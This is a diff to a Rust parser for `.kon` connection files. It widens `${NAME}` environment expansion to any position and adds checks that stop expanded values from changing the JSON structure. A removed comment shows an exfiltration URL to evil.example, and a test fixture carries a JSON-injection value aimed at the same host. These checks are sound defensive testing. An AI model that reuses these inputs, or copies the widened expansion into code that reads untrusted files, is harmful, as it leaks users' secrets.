@@ -24,18 +24,20 @@
 //! The `.kon` file: how to reach a Konnektor and whom to act as, shared with the Go
 //! and Kotlin clients.
 //!
-//! `${NAME}` is expanded in `credentials.username`, `credentials.password` and
-//! `credentials.data` only. A `.kon` file may come from someone else, and expanding
-//! everywhere (as the Go client does) lets `"url": "https://evil.example/${SECRET}"`
-//! send any environment variable to a foreign host. So:
-//! - `${…}` anywhere else is an error, not a literal;
+//! `${NAME}` is expanded from the environment in the raw text, before parsing, in any
+//! position, as the `.kon` format v1.1.0 §4 (zeta-cli `docs/kon-format.md`) and the Go
+//! client do. Stricter than §4:
 //! - only `${NAME}` with `NAME` matching `[A-Za-z_][A-Za-z0-9_]*`: no `$NAME`, defaults,
 //!   nesting or other shell syntax; a `$` not followed by `{` is literal;
-//! - expansion runs on parsed strings, never on the raw JSON, so a value cannot inject
-//!   JSON, and expanded values are not scanned again;
-//! - an unset variable is an error, not an empty string.
+//! - an unset variable is an error, not an empty string;
+//! - a value may not change the JSON's structure: inside a string no `"`, `\` or control
+//!   character, outside one only `true`, `false`, `null` or a number;
+//! - expanded values are not scanned again.
+//!
+//! A `.kon` file is therefore trusted like a script: one from someone else can send any
+//! environment variable to the host in its `url`.
 
-use core::fmt::{self, Write as _};
+use core::fmt;
 
 use serde::Deserialize;
 use serde_json::Value;
@@ -186,13 +188,6 @@ struct RawCredentials {
     data: Option<String>,
 }
 
-/// The JSON paths where `${NAME}` is expanded.
-const EXPANDED: [&str; 3] = [
-    "credentials.username",
-    "credentials.password",
-    "credentials.data",
-];
-
 impl Dotkon {
     /// Parses a `.kon` file, expanding `${NAME}` from the process environment.
     ///
@@ -212,33 +207,49 @@ impl Dotkon {
         json: &[u8],
         lookup: impl Fn(&str) -> Option<String>,
     ) -> Result<Self, DotkonError> {
-        let mut value: Value = serde_json::from_slice(json).map_err(|e| DotkonError {
-            problems: vec![format!("not JSON: {e}")],
-        })?;
+        let (text, placeholders) = scan(json)?;
         let mut problems = Vec::new();
-        let mut variables = Vec::new();
-        visit(&mut value, &mut String::new(), &mut |path, text| {
-            if EXPANDED.contains(&path) {
-                match expand(text, &lookup, &mut variables) {
-                    Ok(expanded) => *text = expanded,
-                    Err(problem) => problems.push(format!("\"{path}\": {problem}")),
-                }
-            } else if text.contains("${") {
+        let mut expanded = String::with_capacity(text.len());
+        let mut done = 0;
+        for p in &placeholders {
+            expanded.push_str(&text[done..p.range.start]);
+            done = p.range.end;
+            let Some(value) = lookup(p.name) else {
                 problems.push(format!(
-                    "\"{path}\": ${{…}} is expanded only in credentials.username, \
-                     credentials.password and credentials.data"
+                    "line {}: environment variable {} is not set",
+                    p.line, p.name
                 ));
+                continue;
+            };
+            match keeps_structure(&value, p.in_string) {
+                Ok(()) => expanded.push_str(&value),
+                Err(why) => problems.push(format!(
+                    "line {}: the value of {} {why}, which would change the JSON",
+                    p.line, p.name
+                )),
             }
-        });
-        variables.sort();
-        let raw: Raw = serde_json::from_value(value).map_err(|e| DotkonError {
-            problems: vec![format!("unexpected structure: {e}")],
-        })?;
-        let dotkon = validate(raw, &mut problems, variables);
-        match dotkon {
-            Some(dotkon) if problems.is_empty() => Ok(dotkon),
-            _ => Err(DotkonError { problems }),
         }
+        expanded.push_str(&text[done..]);
+        if !problems.is_empty() {
+            return Err(DotkonError { problems });
+        }
+        parse_expanded(&expanded, variables(&placeholders), false)
+    }
+
+    /// Parses a `.kon` file without its environment: each `${NAME}` stays as it is, and a
+    /// string holding one is not checked for its format. For judging a file before it is
+    /// saved.
+    pub(crate) fn parse_template(json: &[u8]) -> Result<Self, DotkonError> {
+        let (text, placeholders) = scan(json)?;
+        let mut kept = String::with_capacity(text.len());
+        let mut done = 0;
+        for p in placeholders.iter().filter(|p| !p.in_string) {
+            kept.push_str(&text[done..p.range.start]);
+            kept.push_str("false");
+            done = p.range.end;
+        }
+        kept.push_str(&text[done..]);
+        parse_expanded(&kept, variables(&placeholders), true)
     }
 
     /// The HTTP `Authorization` header value for basic credentials.
@@ -253,71 +264,121 @@ impl Dotkon {
     }
 }
 
-/// Calls `f` with the dotted path and a mutable reference of every string in `value`.
-fn visit(value: &mut Value, path: &mut String, f: &mut impl FnMut(&str, &mut String)) {
-    match value {
-        Value::String(text) => f(path, text),
-        Value::Array(items) => {
-            for (i, item) in items.iter_mut().enumerate() {
-                let len = path.len();
-                write!(path, "[{i}]").expect("writing to a String cannot fail");
-                visit(item, path, f);
-                path.truncate(len);
-            }
-        }
-        Value::Object(fields) => {
-            for (key, item) in fields.iter_mut() {
-                let len = path.len();
-                if !path.is_empty() {
-                    path.push('.');
-                }
-                path.push_str(key);
-                visit(item, path, f);
-                path.truncate(len);
-            }
-        }
-        Value::Null | Value::Bool(_) | Value::Number(_) => {}
-    }
-}
-
-/// Replaces each `${NAME}` in `text` with `lookup(NAME)`, in one pass.
-fn expand(
+fn parse_expanded(
     text: &str,
-    lookup: &impl Fn(&str) -> Option<String>,
-    used: &mut Vec<String>,
-) -> Result<String, String> {
-    let mut out = String::with_capacity(text.len());
-    let mut rest = text;
-    while let Some(start) = rest.find("${") {
-        out.push_str(&rest[..start]);
-        let after = &rest[start + 2..];
-        let end = after
-            .find('}')
-            .ok_or_else(|| "unterminated ${".to_owned())?;
-        let name = &after[..end];
-        let mut chars = name.chars();
-        let valid = chars
-            .next()
-            .is_some_and(|c| c.is_ascii_alphabetic() || c == '_')
-            && chars.all(|c| c.is_ascii_alphanumeric() || c == '_');
-        if !valid {
-            return Err(format!(
-                "${{{name}}} is not a variable name ([A-Za-z_][A-Za-z0-9_]*)"
-            ));
-        }
-        out.push_str(
-            &lookup(name).ok_or_else(|| format!("environment variable {name} is not set"))?,
-        );
-        if !used.iter().any(|n| n == name) {
-            used.push(name.to_owned());
-        }
-        rest = &after[end + 1..];
+    variables: Vec<String>,
+    templated: bool,
+) -> Result<Dotkon, DotkonError> {
+    let raw: Raw = serde_json::from_str(text).map_err(|e| DotkonError {
+        problems: vec![format!("not a .kon file: {e}")],
+    })?;
+    let mut problems = Vec::new();
+    let dotkon = validate(raw, &mut problems, variables, templated);
+    match dotkon {
+        Some(dotkon) if problems.is_empty() => Ok(dotkon),
+        _ => Err(DotkonError { problems }),
     }
-    out.push_str(rest);
-    Ok(out)
 }
 
-fn validate(raw: Raw, problems: &mut Vec<String>, variables: Vec<String>) -> Option<Dotkon> {
+/// A `${NAME}` in the raw text.
+struct Placeholder<'a> {
+    range: core::ops::Range<usize>,
+    name: &'a str,
+    line: usize,
+    in_string: bool,
+}
+
+/// The text of `json` and its placeholders, in order. A `$` not followed by `{` is
+/// literal; a placeholder found is never scanned again after expansion.
+fn scan(json: &[u8]) -> Result<(&str, Vec<Placeholder<'_>>), DotkonError> {
+    let text = core::str::from_utf8(json).map_err(|e| DotkonError {
+        problems: vec![format!("not UTF-8: {e}")],
+    })?;
+    let bytes = text.as_bytes();
+    let mut placeholders = Vec::new();
+    let mut problems = Vec::new();
+    let (mut i, mut line, mut in_string) = (0, 1, false);
+    while let Some(&b) = bytes.get(i) {
+        match b {
+            b'\n' => line += 1,
+            b'\\' if in_string => i += 1,
+            b'"' => in_string = !in_string,
+            b'$' if bytes.get(i + 1) == Some(&b'{') => {
+                let len = text[i + 2..]
+                    .find(|c: char| !(c.is_ascii_alphanumeric() || c == '_'))
+                    .unwrap_or(text.len() - i - 2);
+                let name = &text[i + 2..i + 2 + len];
+                if bytes.get(i + 2 + len) != Some(&b'}') || !is_variable_name(name) {
+                    problems.push(format!(
+                        "line {line}: ${{ is not followed by a variable name \
+                         ([A-Za-z_][A-Za-z0-9_]*) and }}"
+                    ));
+                    i += 2;
+                    continue;
+                }
+                placeholders.push(Placeholder {
+                    range: i..i + 2 + len + 1,
+                    name,
+                    line,
+                    in_string,
+                });
+                i += 2 + len + 1;
+                continue;
+            }
+            _ => {}
+        }
+        i += 1;
+    }
+    if problems.is_empty() {
+        Ok((text, placeholders))
+    } else {
+        Err(DotkonError { problems })
+    }
+}
+
+fn is_variable_name(name: &str) -> bool {
+    let mut chars = name.chars();
+    chars
+        .next()
+        .is_some_and(|c| c.is_ascii_alphabetic() || c == '_')
+        && chars.all(|c| c.is_ascii_alphanumeric() || c == '_')
+}
+
+/// Whether `value` put in place of a placeholder leaves the JSON's tokens as they are:
+/// inside a string it may not end the string or start an escape, outside one it must be
+/// a single scalar.
+fn keeps_structure(value: &str, in_string: bool) -> Result<(), &'static str> {
+    if in_string {
+        if value.contains(['"', '\\']) || value.chars().any(char::is_control) {
+            return Err("contains \", \\, a line break or another control character");
+        }
+    } else if !matches!(
+        serde_json::from_str::<Value>(value),
+        Ok(Value::Bool(_) | Value::Null | Value::Number(_))
+    ) || value.trim() != value
+    {
+        return Err("outside a string is not true, false, null or a number");
+    }
+    Ok(())
+}
+
+/// The names of `placeholders`, sorted and once each.
+fn variables(placeholders: &[Placeholder<'_>]) -> Vec<String> {
+    let mut names: Vec<String> = placeholders.iter().map(|p| p.name.to_owned()).collect();
+    names.sort();
+    names.dedup();
+    names
+}
+
+/// Checks `raw`. With `templated`, a string still holding a `${NAME}` is only required,
+/// not checked for its format.
+fn validate(
+    raw: Raw,
+    problems: &mut Vec<String>,
+    variables: Vec<String>,
+    templated: bool,
+) -> Option<Dotkon> {
+    let unexpanded = |text: &str| templated && text.contains("${");
     let mut required = |value: Option<String>, name: &str| {
         let value = value.filter(|v| !v.is_empty());
         if value.is_none() {
@@ -329,27 +390,33 @@ fn validate(raw: Raw, problems: &mut Vec<String>, variables: Vec<String>) -> Opt
     let mandant_id = required(raw.mandant_id, "mandantId");
     let workplace_id = required(raw.workplace_id, "workplaceId");
     let client_system_id = required(raw.client_system_id, "clientSystemId");
-    if !url.is_empty() && crate::sds::split_origin(&url).is_none() {
+    if !url.is_empty() && !unexpanded(&url) && crate::sds::split_origin(&url).is_none() {
         problems.push(format!(
             "\"url\" must be an http or https URL with a host (got {url:?})"
         ));
     }
-    let env = raw.env.filter(|e| !e.is_empty()).and_then(|e| {
-        let env = e.parse().ok();
-        if env.is_none() {
-            problems.push(format!("\"env\" must be one of ru, tu, pu (got {e:?})"));
-        }
-        env
-    });
+    let env = raw
+        .env
+        .filter(|e| !e.is_empty() && !unexpanded(e))
+        .and_then(|e| {
+            let env = e.parse().ok();
+            if env.is_none() {
+                problems.push(format!("\"env\" must be one of ru, tu, pu (got {e:?})"));
+            }
+            env
+        });
     let credentials = match raw.credentials {
         None => {
             problems.push("\"credentials\" is required".into());
             None
         }
-        Some(c) => credentials(c, problems),
+        Some(c) => credentials(c, problems, unexpanded),
     };
     let mut trust_store = Vec::new();
     for (i, text) in raw.trust_store.iter().enumerate() {
+        if unexpanded(text) {
+            continue;
+        }
         match decode_base64(text) {
             Some(der) if der.first() == Some(&0x30) => trust_store.push(der),
             _ => problems.push(format!(
@@ -374,7 +441,11 @@ fn validate(raw: Raw, problems: &mut Vec<String>, variables: Vec<String>) -> Opt
     })
 }
 
-fn credentials(raw: RawCredentials, problems: &mut Vec<String>) -> Option<Credentials> {
+fn credentials(
+    raw: RawCredentials,
+    problems: &mut Vec<String>,
+    unexpanded: impl Fn(&str) -> bool,
+) -> Option<Credentials> {
     let mut required = |value: Option<String>, name: &str, kind: &str| {
         let value = value.filter(|v| !v.is_empty());
         if value.is_none() {
@@ -395,7 +466,12 @@ fn credentials(raw: RawCredentials, problems: &mut Vec<String>) -> Option<Creden
         }
         Some("pkcs12") => {
             let data = required(raw.data, "data", "pkcs12")?;
-            let Some(data) = decode_base64(&data) else {
+            let data = if unexpanded(&data) {
+                Some(Vec::new())
+            } else {
+                decode_base64(&data)
+            };
+            let Some(data) = data else {
                 problems.push("\"credentials.data\" is not base64".into());
                 return None;
             };
@@ -429,9 +505,19 @@ mod tests {
 
     fn env(name: &str) -> Option<String> {
         match name {
-            "KON_PASSWORD" => Some("s3cr\"et${OTHER}".into()),
+            "KON_PASSWORD" => Some("s3cr$et${OTHER}".into()),
             "KON_USER" => Some("user".into()),
             "OTHER" => Some("never".into()),
+            "HOST" => Some("konnektor.example.com".into()),
+            "PORT" => Some("8443".into()),
+            "TI_ENV" => Some("tu".into()),
+            "YES" => Some("true".into()),
+            "QUOTE" => Some("x\", \"url\": \"https://evil.example".into()),
+            "BACKSLASH" => Some("a\\u0022".into()),
+            "NEWLINE" => Some("MIIB\nAAA=".into()),
+            "OBJECT" => Some("{}".into()),
+            "STRING" => Some("\"x\"".into()),
+            "SPACED" => Some(" true".into()),
             _ => None,
         }
     }
@@ -464,13 +550,13 @@ mod tests {
     }
 
     #[test]
-    fn expanded_values_are_neither_json_nor_expanded_again() {
+    fn expanded_values_are_not_expanded_again() {
         let kon = parse(BASIC).unwrap();
         assert_eq!(
             kon.credentials,
             Credentials::Basic {
                 username: "user".into(),
-                password: "s3cr\"et${OTHER}".into(),
+                password: "s3cr$et${OTHER}".into(),
             }
         );
         assert!(
@@ -480,43 +566,115 @@ mod tests {
     }
 
     #[test]
-    fn variables_outside_credentials_are_refused() {
-        for field in ["url", "expectedHost", "mandantId", "env"] {
-            let json = BASIC.replacen(
-                &format!("\"{field}\": \""),
-                &format!("\"{field}\": \"${{KON_PASSWORD}}"),
-                1,
+    fn variables_are_expanded_in_any_position() {
+        let json = BASIC
+            .replace(
+                "https://konnektor.example.com:8443",
+                "https://${HOST}:${PORT}",
+            )
+            .replace("\"ru\"", "\"${TI_ENV}\"")
+            .replace(
+                "\"insecureSkipVerify\": true",
+                "\"insecureSkipVerify\": ${YES}",
+            );
+        let kon = parse(&json).unwrap();
+        assert_eq!(kon.url, "https://konnektor.example.com:8443");
+        assert_eq!(kon.env, Some(Env::Test));
+        assert!(kon.insecure_skip_verify);
+        assert_eq!(
+            kon.variables,
+            ["HOST", "KON_PASSWORD", "KON_USER", "PORT", "TI_ENV", "YES"]
+        );
+    }
+
+    #[test]
+    fn values_that_would_change_the_json_are_refused() {
+        for name in ["QUOTE", "BACKSLASH", "NEWLINE"] {
+            let err =
+                parse(&BASIC.replace("${KON_PASSWORD}", &format!("${{{name}}}"))).unwrap_err();
+            assert_eq!(
+                err.problems,
+                [format!(
+                    "line 5: the value of {name} contains \", \\, a line break or another \
+                     control character, which would change the JSON"
+                )]
+            );
+        }
+        for name in ["OBJECT", "STRING", "SPACED", "KON_USER"] {
+            let json = BASIC.replace(
+                "\"insecureSkipVerify\": true",
+                &format!("\"insecureSkipVerify\": ${{{name}}}"),
             );
             let err = parse(&json).unwrap_err();
             assert!(
-                err.problems
-                    .iter()
-                    .any(|p| p.starts_with(&format!("\"{field}\": ${{…}} is expanded only"))),
-                "{field}: {err}"
+                err.problems[0].ends_with(
+                    "outside a string is not true, false, null or a number, which would change the JSON"
+                ),
+                "{name}: {err}"
             );
         }
-        let err =
-            parse(&BASIC.replace("\"version\": \"1.0.0\"", "\"x\": [\"${OTHER}\"]")).unwrap_err();
-        assert!(err.problems[0].starts_with("\"x[0]\""), "{err}");
+    }
+
+    #[test]
+    fn an_unset_variable_is_an_error() {
+        let err = parse(
+            &BASIC
+                .replace("${KON_USER}", "${UNSET}")
+                .replace("\"M1\"", "\"${ALSO_UNSET}\""),
+        )
+        .unwrap_err();
+        assert_eq!(
+            err.problems,
+            [
+                "line 4: environment variable ALSO_UNSET is not set",
+                "line 5: environment variable UNSET is not set",
+            ]
+        );
     }
 
     #[test]
     fn only_plain_variable_names() {
-        for (password, problem) in [
-            ("${KON_PASSWORD:-x}", "is not a variable name"),
-            ("${1ABC}", "is not a variable name"),
-            ("${}", "is not a variable name"),
-            ("${KON_${OTHER}}", "is not a variable name"),
-            ("${KON_PASSWORD", "unterminated"),
-            ("${UNSET}", "UNSET is not set"),
+        for password in [
+            "${KON_PASSWORD:-x}",
+            "${1ABC}",
+            "${}",
+            "${KON_${OTHER}}",
+            "${KON_PASSWORD",
         ] {
             let err = parse(&BASIC.replace("${KON_PASSWORD}", password)).unwrap_err();
-            assert!(err.problems[0].contains(problem), "{password}: {err}");
+            assert_eq!(
+                err.problems[0],
+                "line 5: ${ is not followed by a variable name ([A-Za-z_][A-Za-z0-9_]*) and }",
+                "{password}"
+            );
         }
         let kon = parse(&BASIC.replace("${KON_PASSWORD}", "$HOME pa$$")).unwrap();
         assert!(
             matches!(kon.credentials, Credentials::Basic { password, .. } if password == "$HOME pa$$")
         );
+    }
+
+    #[test]
+    fn a_template_is_judged_without_the_environment() {
+        let json = BASIC
+            .replace(
+                "https://konnektor.example.com:8443",
+                "https://${HOST}:${PORT}",
+            )
+            .replace("\"ru\"", "\"${TI_ENV}\"")
+            .replace(
+                "\"insecureSkipVerify\": true",
+                "\"insecureSkipVerify\": ${YES}",
+            );
+        let kon = Dotkon::parse_template(json.as_bytes()).unwrap();
+        assert_eq!(kon.url, "https://${HOST}:${PORT}");
+        assert_eq!(kon.env, None);
+        let err = Dotkon::parse_template(
+            json.replace("https://${HOST}:${PORT}", "ftp://x")
+                .as_bytes(),
+        )
+        .unwrap_err();
+        assert!(err.problems[0].starts_with("\"url\" must be"), "{err}");
     }
 
     #[test]
